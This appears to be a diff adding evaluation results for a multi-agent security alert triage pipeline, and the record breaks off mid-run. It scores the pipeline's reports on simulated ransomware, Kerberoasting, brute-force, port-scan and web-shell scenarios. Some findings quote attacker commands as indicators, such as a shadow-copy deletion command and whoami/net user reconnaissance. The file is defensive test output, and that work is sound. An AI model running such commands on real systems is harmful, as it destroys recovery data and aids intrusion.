@@ -1,0 +1,1928 @@
+{
+  "evaluation": "scenarios",
+  "attempt": 2,
+  "run_at_utc": "2026-12-17T11:25:14+00:00",
+  "frozen_check": {
+    "frozen": true,
+    "matches": true,
+    "changed_files": []
+  },
+  "python": "3.12.10",
+  "models": {
+    "primary": "gemini-3.5-flash-lite",
+    "fallback": "gemini-3.1-flash-lite"
+  },
+  "repeats": 3,
+  "summary": {
+    "runs": 36,
+    "scored_runs": 36,
+    "E4_classification": {
+      "confusion": {
+        "tp": 21,
+        "fn": 0,
+        "fp": 0,
+        "tn": 15
+      },
+      "recall": {
+        "value": 1.0,
+        "successes": 21,
+        "total": 21,
+        "ci95": [
+          0.845,
+          1.0
+        ]
+      },
+      "precision": {
+        "value": 1.0,
+        "successes": 21,
+        "total": 21,
+        "ci95": [
+          0.845,
+          1.0
+        ]
+      },
+      "accuracy": {
+        "value": 1.0,
+        "successes": 36,
+        "total": 36,
+        "ci95": [
+          0.904,
+          1.0
+        ]
+      }
+    },
+    "E4_severity_in_accepted_set": {
+      "value": 1.0,
+      "successes": 36,
+      "total": 36,
+      "ci95": [
+        0.904,
+        1.0
+      ]
+    },
+    "E5_runs_with_overclaim": {
+      "value": 0.0,
+      "successes": 0,
+      "total": 36,
+      "ci95": [
+        0.0,
+        0.096
+      ]
+    },
+    "E5_scenarios_with_overclaim_in_any_run": [],
+    "E5_key_facts_mentioned": {
+      "value": 1.0,
+      "successes": 45,
+      "total": 45,
+      "ci95": [
+        0.921,
+        1.0
+      ]
+    },
+    "E6_mean_supported_ratio": 0.897,
+    "E7_reached_final_gate": {
+      "value": 1.0,
+      "successes": 36,
+      "total": 36,
+      "ci95": [
+        0.904,
+        1.0
+      ]
+    },
+    "E7_consistency": {
+      "value": 1.0,
+      "successes": 12,
+      "total": 12,
+      "ci95": [
+        0.757,
+        1.0
+      ]
+    },
+    "mean_seconds_per_run": 21.9
+  },
+  "runs": [
+    {
+      "scenario": "S01",
+      "repeat": 1,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "critical",
+      "alert_type": "Ransomware activity",
+      "findings": 8,
+      "checked": 8,
+      "supported": 8,
+      "unsupported": [],
+      "overclaims": [],
+      "mentions": {
+        "found": 2,
+        "total": 2,
+        "missing": []
+      },
+      "executive_summary": "An incident involving ransomware activity was detected on target host FILE01 with a critical final severity [F1, F2]. The activity featured confirmed malicious behavior consistent with a ransomware attack, including shadow copy deletion, mass file renaming, and ransom note creation [F1].",
+      "claims": [
+        "F1: Alert classified as 'Ransomware activity' with preliminary severity 'critical'. The alert shows confirmed malicious behavior consistent with a ransomware attack, including the deletion of shadow copies using vssadmin, mass file renaming with a .locked extension, and the creation of ransom note files.",
+        "F2: Affected host: FILE01 - Target host where the suspicious commands and file modifications occurred",
+        "F3: Affected user: svc-files - User account used during the shadow copy deletion activity",
+        "F4: Suspicious process: cmd.exe - Process used to execute the shadow copy deletion command",
+        "F5: Suspicious command_line: vssadmin delete shadows /all /quiet - Command used to delete volume shadow copies to prevent recovery",
+        "F6: Affected file_path: D:\\Shares\\Finance - Directory where mass file renaming took place",
+        "F7: Suspicious file_path: README_RESTORE.txt - Ransom note file created across multiple folders",
+        "F8: Finding F1 maps to ATT&CK T1486 Data Encrypted for Impact (tactic: Impact). The finding explicitly describes mass file renaming with a .locked extension and encryption consistent with a ransomware attack."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 17.3
+    },
+    {
+      "scenario": "S01",
+      "repeat": 2,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "critical",
+      "alert_type": "Ransomware activity",
+      "findings": 6,
+      "checked": 6,
+      "supported": 6,
+      "unsupported": [],
+      "overclaims": [],
+      "mentions": {
+        "found": 2,
+        "total": 2,
+        "missing": []
+      },
+      "executive_summary": "An alert classified as Ransomware activity with a critical severity was detected on the targeted file server FILE01 [F1, F2]. The activity involved the user account svc-files and included shadow copy deletion, mass file renaming, and the creation of ransom notes [F1, F3].",
+      "claims": [
+        "F1: Alert classified as 'Ransomware activity' with preliminary severity 'critical'. The alert shows clear indicators of active ransomware activity, including shadow copy deletion via vssadmin, mass file renaming with an unfamiliar extension, and the creation of ransom notes across multiple folders.",
+        "F2: Affected host: FILE01 - Targeted file server where the ransomware activity took place.",
+        "F3: Affected user: svc-files - User account used during the ransomware execution.",
+        "F4: Suspicious process: cmd.exe - Command processor used to execute shadow copy deletion.",
+        "F5: Suspicious command_line: vssadmin delete shadows /all /quiet - Command commonly used by ransomware to remove volume shadow copies and prevent recovery.",
+        "F6: Affected file_path: D:\\Shares\\Finance - Directory where mass file encryption and renaming occurred."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 18.9
+    },
+    {
+      "scenario": "S01",
+      "repeat": 3,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "critical",
+      "alert_type": "Ransomware activity",
+      "findings": 5,
+      "checked": 5,
+      "supported": 5,
+      "unsupported": [],
+      "overclaims": [],
+      "mentions": {
+        "found": 2,
+        "total": 2,
+        "missing": []
+      },
+      "executive_summary": "An alert classified as 'Ransomware activity' with a preliminary severity of 'critical' was observed on host FILE01 [F1, F2]. The incident involves shadow copy deletion, mass file renaming with a .locked extension, and the creation of ransom notes, which is indicative of an active, confirmed ransomware encryption process [F1].",
+      "claims": [
+        "F1: Alert classified as 'Ransomware activity' with preliminary severity 'critical'. The combination of shadow copy deletion, mass file renaming with a .locked extension, and the creation of ransom notes is indicative of an active, confirmed ransomware encryption process.",
+        "F2: Affected host: FILE01 - Host where the malicious activities were observed.",
+        "F3: Affected user: svc-files - Service account used to execute the malicious commands and file modifications.",
+        "F4: Suspicious command_line: vssadmin delete shadows /all /quiet - Command used to remove system recovery backups, a common step in ransomware attacks.",
+        "F5: Suspicious file_path: README_RESTORE.txt - File name identified as a ransom note."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 23.9
+    },
+    {
+      "scenario": "S02",
+      "repeat": 1,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "informational",
+      "alert_type": "Brute-force logon followed by success",
+      "findings": 5,
+      "checked": 5,
+      "supported": 4,
+      "unsupported": [
+        {
+          "id": "F3",
+          "reason": "quoted value is too short to count as proof"
+        }
+      ],
+      "overclaims": [],
+      "mentions": {
+        "found": 1,
+        "total": 1,
+        "missing": []
+      },
+      "executive_summary": "An alert classified as 'Brute-force logon followed by success' was investigated on target workstation WS-HR-03 involving source IP 10.20.4.15 [F1, F2, F4]. The activity is fully explained by a legitimate password reset documented in a helpdesk ticket [F1]. The final severity is informational [F1].",
+      "claims": [
+        "F1: Alert classified as 'Brute-force logon followed by success' with preliminary severity 'informational'. The alert shows multiple failed logons followed by a successful logon from the user's own workstation, which is fully explained by a legitimate password reset documented in a helpdesk ticket.",
+        "F2: Affected host: WS-HR-03 - Target workstation where the logons occurred",
+        "F3: Affected user: anita - User account targeted by the logon attempts",
+        "F4: Suspicious ip: 10.20.4.15 - Source IP of the failed and successful logon attempts",
+        "F5: Finding F1 maps to ATT&CK T1110 Brute Force (tactic: Credential Access). The finding describes a 'Brute-force logon' event with multiple failed logons followed by a successful logon."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 10.7
+    },
+    {
+      "scenario": "S02",
+      "repeat": 2,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "informational",
+      "alert_type": "Brute-force logon followed by success",
+      "findings": 5,
+      "checked": 5,
+      "supported": 4,
+      "unsupported": [
+        {
+          "id": "F3",
+          "reason": "quoted value is too short to count as proof"
+        }
+      ],
+      "overclaims": [],
+      "mentions": {
+        "found": 1,
+        "total": 1,
+        "missing": []
+      },
+      "executive_summary": "An alert classified as 'Brute-force logon followed by success' with an informational final severity was generated for host WS-HR-03 [F1, F2]. The activity originated from source IP 10.20.4.15 [F4]. Investigation determined that the failed logons and subsequent success are explained by a legitimate helpdesk password reset ticket for the user who was logging in from her own workstation [F1].",
+      "claims": [
+        "F1: Alert classified as 'Brute-force logon followed by success' with preliminary severity 'informational'. The failed logons and subsequent success are explained by a legitimate helpdesk password reset ticket for the user who was logging in from her own workstation.",
+        "F2: Affected host: WS-HR-03 - Workstation where the login attempts occurred",
+        "F3: Affected user: anita - User account targeted by logon attempts",
+        "F4: Suspicious ip: 10.20.4.15 - Source IP of the failed and successful logon attempts",
+        "F5: Finding F1 maps to ATT&CK T1110 Brute Force (tactic: Credential Access). The finding explicitly classifies the alert as 'Brute-force logon followed by success'."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 9.1
+    },
+    {
+      "scenario": "S02",
+      "repeat": 3,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "informational",
+      "alert_type": "Failed logons followed by successful logon",
+      "findings": 4,
+      "checked": 4,
+      "supported": 3,
+      "unsupported": [
+        {
+          "id": "F3",
+          "reason": "quoted value is too short to count as proof"
+        }
+      ],
+      "overclaims": [],
+      "mentions": {
+        "found": 1,
+        "total": 1,
+        "missing": []
+      },
+      "executive_summary": "An alert was triggered for failed logons followed by a successful logon on host WS-HR-03 [F1, F4]. The activity originated from the user's own workstation with IP address 10.20.4.15 [F1, F2]. This event correlates with a verified helpdesk password reset ticket following a holiday [F1]. Final severity: informational.",
+      "claims": [
+        "F1: Alert classified as 'Failed logons followed by successful logon' with preliminary severity 'informational'. The failed logons and subsequent successful logon originate from the user's own workstation and correlate with a verified helpdesk password reset ticket after a holiday.",
+        "F2: Affected ip: 10.20.4.15 - Originating IP address corresponding to the user's own workstation.",
+        "F3: Affected user: anita - Target user account involved in the logon events and password reset ticket.",
+        "F4: Affected host: WS-HR-03 - Target workstation associated with the logon events."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 41.3
+    },
+    {
+      "scenario": "S03",
+      "repeat": 1,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "high",
+      "alert_type": "Kerberoasting",
+      "findings": 6,
+      "checked": 6,
+      "supported": 4,
+      "unsupported": [
+        {
+          "id": "F2",
+          "reason": "quoted value is too short to count as proof"
+        },
+        {
+          "id": "F5",
+          "reason": "quoted value is too short to count as proof"
+        }
+      ],
+      "overclaims": [],
+      "mentions": {
+        "found": 2,
+        "total": 2,
+        "missing": []
+      },
+      "executive_summary": "An alert classified as Kerberoasting was triggered with a final severity of high [F1]. The investigation identified suspicious credential access activity originating from workstation WS-DEV-09 [F3, F6].",
+      "claims": [
+        "F1: Alert classified as 'Kerberoasting' with preliminary severity 'high'. The user account m.rao requested service tickets with weak RC4 encryption for 37 different service accounts within a short 4-minute window, which significantly deviates from normal baseline behavior and strongly indicates Kerberoasting activity.",
+        "F2: Affected user: m.rao - The user account whose credentials or session were used to request multiple service tickets.",
+        "F3: Affected host: WS-DEV-09 - The workstation from which the rapid service ticket requests originated.",
+        "F4: Affected ip: 10.20.7.31 - IP address associated with the source workstation WS-DEV-09.",
+        "F5: Suspicious event_id: 4769 - A Kerberos service ticket was requested, which repeated rapidly for 37 service accounts.",
+        "F6: Finding F1 maps to ATT&CK T1558.003 Kerberoasting (tactic: Credential Access). The finding explicitly describes Kerberoasting activity where service tickets with weak RC4 encryption were requested for multiple service accounts."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 17.3
+    },
+    {
+      "scenario": "S03",
+      "repeat": 2,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "high",
+      "alert_type": "Kerberoasting",
+      "findings": 7,
+      "checked": 7,
+      "supported": 5,
+      "unsupported": [
+        {
+          "id": "F2",
+          "reason": "quoted value is too short to count as proof"
+        },
+        {
+          "id": "F5",
+          "reason": "quoted value is too short to count as proof"
+        }
+      ],
+      "overclaims": [],
+      "mentions": {
+        "found": 2,
+        "total": 2,
+        "missing": []
+      },
+      "executive_summary": "An alert classified as Kerberoasting was triggered with a final severity of high [F1]. The user m.rao requested service tickets with weak RC4 encryption for 37 different service accounts within a short 4-minute window from the development workstation WS-DEV-09 at IP address 10.20.7.31 [F1, F3, F4, F6]. This activity strongly deviates from normal behavior and indicates potential Kerberoasting activity under ATT&CK T1558.003 [F1, F7].",
+      "claims": [
+        "F1: Alert classified as 'Kerberoasting' with preliminary severity 'high'. The user m.rao requested service tickets with weak RC4 encryption for 37 different service accounts within a short 4-minute window from a development workstation, which strongly deviates from normal behavior and indicates potential Kerberoasting activity.",
+        "F2: Affected user: m.rao - User account used to request the service tickets",
+        "F3: Affected host: WS-DEV-09 - Workstation from which the service ticket requests originated",
+        "F4: Affected ip: 10.20.7.31 - IP address of the workstation making the requests",
+        "F5: Suspicious event_id: 4769 - Event ID associated with Kerberos service ticket requests",
+        "F6: Suspicious other: 0x17 RC4 - Weak encryption type requested for bulk service tickets, indicative of Kerberoasting",
+        "F7: Finding F1 maps to ATT&CK T1558.003 Kerberoasting (tactic: Credential Access). The finding explicitly describes 'Kerberoasting' activity involving the user requesting service tickets with weak RC4 encryption for multiple service accounts."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 10.6
+    },
+    {
+      "scenario": "S03",
+      "repeat": 3,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "high",
+      "alert_type": "Kerberoasting behavior",
+      "findings": 7,
+      "checked": 7,
+      "supported": 4,
+      "unsupported": [
+        {
+          "id": "F4",
+          "reason": "quoted value is too short to count as proof"
+        },
+        {
+          "id": "F5",
+          "reason": "quoted value is too short to count as proof"
+        },
+        {
+          "id": "F6",
+          "reason": "quoted value is too short to count as proof"
+        }
+      ],
+      "overclaims": [],
+      "mentions": {
+        "found": 2,
+        "total": 2,
+        "missing": []
+      },
+      "executive_summary": "An alert classified as 'Kerberoasting behavior' with a preliminary severity of 'high' was triggered for the user account m.rao [F1]. The activity originated from host WS-DEV-09 at IP address 10.20.7.31 [F2, F3].",
+      "claims": [
+        "F1: Alert classified as 'Kerberoasting behavior' with preliminary severity 'high'. The user account m.rao performed an abnormally high volume of service ticket requests using weak RC4 encryption, which is a common indicator of a Kerberoasting attack aimed at extracting service account password hashes.",
+        "F2: Affected host: WS-DEV-09 - Host where the suspicious service ticket requests originated.",
+        "F3: Affected ip: 10.20.7.31 - IP address of the host originating the service ticket requests.",
+        "F4: Affected user: m.rao - User account used to perform the mass service ticket requests.",
+        "F5: Suspicious event_id: 4769 - Windows Event ID associated with Kerberos service ticket requests.",
+        "F6: Suspicious other: 0x17 - Weak RC4 encryption type often abused in Kerberoasting attacks.",
+        "F7: Finding F1 maps to ATT&CK T1558.003 Kerberoasting (tactic: Credential Access). The finding explicitly describes 'Kerberoasting behavior' where service ticket requests were performed to extract password hashes."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 23.6
+    },
+    {
+      "scenario": "S04",
+      "repeat": 1,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "informational",
+      "alert_type": "Port Scan",
+      "findings": 5,
+      "checked": 5,
+      "supported": 5,
+      "unsupported": [],
+      "overclaims": [],
+      "mentions": {
+        "found": 1,
+        "total": 1,
+        "missing": []
+      },
+      "executive_summary": "An alert classified as 'Port Scan' with informational severity was triggered by firewall FW-EDGE [F1, F4]. The activity originates from the IP address 10.20.9.5, which has been identified as an approved vulnerability scanner targeting the 10.20.0.0/16 network range [F2, F3, F4]. Investigation confirms that this port scan activity matches an authorized weekly vulnerability scan approved via change ticket CHG-5521 [F1].",
+      "claims": [
+        "F1: Alert classified as 'Port Scan' with preliminary severity 'informational'. The port scan activity matches an approved weekly vulnerability scan authorised via change ticket CHG-5521.",
+        "F2: Suspicious ip: 10.20.9.5 - Source IP performing the port scan, identified as the approved vulnerability scanner.",
+        "F3: Affected other: 10.20.0.0/16 - Target network range of the scan.",
+        "F4: Affected host: FW-EDGE - Firewall logging the port scan detection.",
+        "F5: Finding F1 maps to ATT&CK T1595.002 Vulnerability Scanning (tactic: Reconnaissance). The finding explicitly describes an alert classified as 'Port Scan' matching vulnerability scan activity."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 24.5
+    },
+    {
+      "scenario": "S04",
+      "repeat": 2,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "informational",
+      "alert_type": "Port scan activity",
+      "findings": 4,
+      "checked": 4,
+      "supported": 4,
+      "unsupported": [],
+      "overclaims": [],
+      "mentions": {
+        "found": 1,
+        "total": 1,
+        "missing": []
+      },
+      "executive_summary": "An alert classified as 'Port scan activity' with a preliminary severity of 'informational' was triggered on firewall FW-EDGE [F1, F3]. The final severity of this report is informational [F1].",
+      "claims": [
+        "F1: Alert classified as 'Port scan activity' with preliminary severity 'informational'. The port scan activity is accounted for and authorized by an approved change ticket (CHG-5521) for the weekly vulnerability scan, making this benign activity.",
+        "F2: Suspicious ip: 10.20.9.5 - Source IP performing the port scan, identified as the authorized vulnerability scanner VULN-SCAN-01.",
+        "F3: Affected host: FW-EDGE - Firewall logging the incoming port scan activity.",
+        "F4: Finding F1 maps to ATT&CK T1595.002 Vulnerability Scanning (tactic: Reconnaissance). The finding is explicitly classified as Port scan activity described as a weekly vulnerability scan."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 26.4
+    },
+    {
+      "scenario": "S04",
+      "repeat": 3,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "informational",
+      "alert_type": "Authorized vulnerability scan",
+      "findings": 5,
+      "checked": 5,
+      "supported": 5,
+      "unsupported": [],
+      "overclaims": [],
+      "mentions": {
+        "found": 1,
+        "total": 1,
+        "missing": []
+      },
+      "executive_summary": "An alert classified as an authorized vulnerability scan with a preliminary severity of informational was reviewed [F1]. The activity is associated with the authorized vulnerability scanner IP 10.20.9.5 and hostname VULN-SCAN-01 [F2, F4], and matches an approved and scheduled change ticket CHG-5521 for a weekly authenticated vulnerability scan [F1, F3]. Final severity: informational.",
+      "claims": [
+        "F1: Alert classified as 'Authorized vulnerability scan' with preliminary severity 'informational'. The port scan activity matches an approved and scheduled change ticket (CHG-5521) for the weekly authenticated vulnerability scan from the authorized scanner IP.",
+        "F2: Affected ip: 10.20.9.5 - Authorized vulnerability scanner IP associated with approved change ticket CHG-5521",
+        "F3: Affected other: CHG-5521 - Change ticket approving the vulnerability scan activity",
+        "F4: Affected host: VULN-SCAN-01 - Authorized vulnerability scanner hostname",
+        "F5: Finding F1 maps to ATT&CK T1595.002 Vulnerability Scanning (tactic: Reconnaissance). The finding specifically describes vulnerability scan activity matching the scheduled weekly vulnerability scan."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 6.3
+    },
+    {
+      "scenario": "S05",
+      "repeat": 1,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "high",
+      "alert_type": "Brute-force logon followed by success",
+      "findings": 7,
+      "checked": 7,
+      "supported": 4,
+      "unsupported": [
+        {
+          "id": "F3",
+          "reason": "quoted value is too short to count as proof"
+        },
+        {
+          "id": "F5",
+          "reason": "quoted value is too short to count as proof"
+        },
+        {
+          "id": "F6",
+          "reason": "quoted value is too short to count as proof"
+        }
+      ],
+      "overclaims": [],
+      "mentions": {
+        "found": 1,
+        "total": 1,
+        "missing": []
+      },
+      "executive_summary": "An alert classified as 'Brute-force logon followed by success' was investigated, indicating a likely successful brute-force attack against a user account with a final severity of high [F1]. Multiple failed logon attempts followed by a successful VPN logon originated from the external IP address 198.51.100.77 at the VPN-GW gateway host [F1, F2, F4].",
+      "claims": [
+        "F1: Alert classified as 'Brute-force logon followed by success' with preliminary severity 'high'. Multiple failed logon attempts followed by a successful logon from the same external IP address indicates a likely successful brute-force attack against a user account.",
+        "F2: Suspicious ip: 198.51.100.77 - Origin of multiple failed logon attempts and subsequent successful VPN logon.",
+        "F3: Affected user: jdoe - Target user account for the repeated failed logons and successful connection.",
+        "F4: Affected host: VPN-GW - Gateway host where the authentication attempts occurred.",
+        "F5: Suspicious event_id: 4625 - Failed logon event ID indicating repeated authentication failures.",
+        "F6: Suspicious event_id: 4624 - Successful logon event ID following the brute-force attempts.",
+        "F7: Finding F1 maps to ATT&CK T1110 Brute Force (tactic: Credential Access). The alert is classified as 'Brute-force logon followed by success' based on multiple failed logon attempts followed by a successful logon."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 27.6
+    },
+    {
+      "scenario": "S05",
+      "repeat": 2,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "high",
+      "alert_type": "Brute-force logon followed by success",
+      "findings": 7,
+      "checked": 7,
+      "supported": 4,
+      "unsupported": [
+        {
+          "id": "F3",
+          "reason": "quoted value is too short to count as proof"
+        },
+        {
+          "id": "F5",
+          "reason": "quoted value is too short to count as proof"
+        },
+        {
+          "id": "F6",
+          "reason": "quoted value is too short to count as proof"
+        }
+      ],
+      "overclaims": [],
+      "mentions": {
+        "found": 1,
+        "total": 1,
+        "missing": []
+      },
+      "executive_summary": "An alert classified as 'Brute-force logon followed by success' with final severity high was triggered on the VPN gateway VPN-GW [F1, F4]. The activity involved multiple failed logon attempts followed shortly by a successful VPN logon originating from the external IP address 198.51.100.77 [F1, F2]. This pattern is consistent with potential credential stuffing or password spraying leading to unauthorized access [F1].",
+      "claims": [
+        "F1: Alert classified as 'Brute-force logon followed by success' with preliminary severity 'high'. Multiple failed logon attempts followed shortly by a successful logon from the same external IP address strongly suggests potential credential stuffing or password spraying leading to unauthorized access.",
+        "F2: Suspicious ip: 198.51.100.77 - Origin of multiple failed logon attempts and subsequent successful VPN logon.",
+        "F3: Affected user: jdoe - Target user account experiencing brute-force activity and successful login.",
+        "F4: Affected host: VPN-GW - VPN gateway targeted by the logon events.",
+        "F5: Suspicious event_id: 4625 - Failed logon event ID.",
+        "F6: Suspicious event_id: 4624 - Successful logon event ID.",
+        "F7: Finding F1 maps to ATT&CK T1110 Brute Force (tactic: Credential Access). The finding explicitly classifies the alert as 'Brute-force logon followed by success' based on multiple failed logon attempts."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 22.0
+    },
+    {
+      "scenario": "S05",
+      "repeat": 3,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "high",
+      "alert_type": "Brute-force logon followed by success",
+      "findings": 5,
+      "checked": 5,
+      "supported": 4,
+      "unsupported": [
+        {
+          "id": "F3",
+          "reason": "quoted value is too short to count as proof"
+        }
+      ],
+      "overclaims": [],
+      "mentions": {
+        "found": 1,
+        "total": 1,
+        "missing": []
+      },
+      "executive_summary": "An alert was triggered for a brute-force logon followed by success with a final severity of high [F1]. Multiple failed logons followed by a successful authentication occurred on the VPN-GW target VPN gateway from the external IP address 198.51.100.77 [F1, F2, F4].",
+      "claims": [
+        "F1: Alert classified as 'Brute-force logon followed by success' with preliminary severity 'high'. Multiple failed logons (52) followed by a successful authentication from the same external IP address strongly indicates a brute-force or credential stuffing attack that may have successfully compromised the user account.",
+        "F2: Suspicious ip: 198.51.100.77 - Origin of the multiple failed login attempts and subsequent successful connection",
+        "F3: Affected user: jdoe - Target user account of the brute-force and successful logon",
+        "F4: Affected host: VPN-GW - Target VPN gateway handling the authentication requests",
+        "F5: Finding F1 maps to ATT&CK T1110 Brute Force (tactic: Credential Access). The finding notes multiple failed logons followed by a successful authentication indicating a brute-force attack."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 22.3
+    },
+    {
+      "scenario": "S06",
+      "repeat": 1,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "critical",
+      "alert_type": "Web shell creation and execution",
+      "findings": 8,
+      "checked": 8,
+      "supported": 8,
+      "unsupported": [],
+      "overclaims": [],
+      "mentions": {
+        "found": 1,
+        "total": 1,
+        "missing": []
+      },
+      "executive_summary": "An incident involving web shell creation and execution was detected on host WEB-IIS02 [F1, F2]. A new .aspx file was created in the web root by the IIS worker process w3wp.exe, which was followed afterwards by an HTTP request from external IP address 203.0.113.88 and the execution of reconnaissance commands [F1, F3, F4, F5, F6]. This indicates a confirmed web shell upload and active remote code execution [F1].",
+      "claims": [
+        "F1: Alert classified as 'Web shell creation and execution' with preliminary severity 'critical'. A new .aspx file was created in the web root by the IIS worker process, followed immediately by an HTTP request to that file and the spawning of a command shell executing reconnaissance commands (whoami && net user). This indicates a confirmed web shell upload and active remote code execution.",
+        "F2: Affected host: WEB-IIS02 - The victim web server where the web shell was created and commands executed.",
+        "F3: Suspicious file_path: C:\\inetpub\\wwwroot\\uploads\\help.aspx - Suspicious newly created ASPX file in the web root, indicative of a web shell.",
+        "F4: Suspicious process: w3wp.exe - IIS worker process that created the web shell and spawned a command shell.",
+        "F5: Suspicious ip: 203.0.113.88 - External IP address interacting with the newly created web shell.",
+        "F6: Suspicious command_line: cmd.exe /c whoami && net user - Reconnaissance commands executed via the web shell.",
+        "F7: Finding F1 maps to ATT&CK T1505.003 Web Shell (tactic: Persistence). The finding states that a new .aspx file was created in the web root indicating a web shell upload.",
+        "F8: Finding F1 maps to ATT&CK T1059.003 Windows Command Shell (tactic: Execution). The finding describes the spawning of a command shell executing reconnaissance commands."
+      ],
+      "trace_agents": [
+        "supervisor",
